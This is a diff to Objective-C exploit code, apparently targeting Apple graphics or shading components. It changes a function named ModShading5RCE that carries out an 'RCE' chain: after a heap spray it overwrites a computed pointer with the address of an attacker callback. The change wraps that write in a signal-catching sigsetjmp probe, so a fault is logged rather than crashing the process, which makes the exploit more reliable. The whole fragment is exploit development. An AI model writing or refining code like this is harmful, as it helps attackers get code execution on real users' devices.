@@ -657,7 +657,23 @@ NSString *ModShading5RCE(void) {
     AvePost([NSString stringWithFormat:@"112611 RCE: step 3 - raw write of &g_rce_cb to "
               "d1+%#x (target=%#llx)", bytes_off, (unsigned long long)(uintptr_t)target_ptr]);
     uint64_t slot = (uint64_t)(uintptr_t)&g_rce_cb;
-    memcpy(target_ptr, &slot, 8);
+    // The relative write itself can fault (the computed target is not always
+    // writable - it depends on where the spray landed this run).  Run it inside
+    // a probe so a fault returns here instead of killing the process.
+    g_tid = (volatile pthread_t)pthread_self();
+    g_faults = 0; g_redirects = 0; g_rce_cfd = NULL;
+    if (sigsetjmp(g_jb, 1) == 0) {
+        g_in_probe = 1;
+        memcpy(target_ptr, &slot, 8);
+        g_in_probe = 0;
+        AvePost(@"112611 RCE: step 3b - relative write completed");
+    } else {
+        g_in_probe = 0;
+        AvePost([NSString stringWithFormat:@"112611 RCE: step 3b - relative write FAULTED "
+                  "(sig=%d far=%#llx pc=%#llx)", g_sig, (unsigned long long)g_far,
+                  (unsigned long long)g_pc]);
+    }
+    g_rce_cfd = d0;
     // Build the string first, then post it: the inline form above needs the
     // message-send bracket closed ("...)]);") and it is easy to get wrong.
     NSString *s4 = [NSString stringWithFormat:
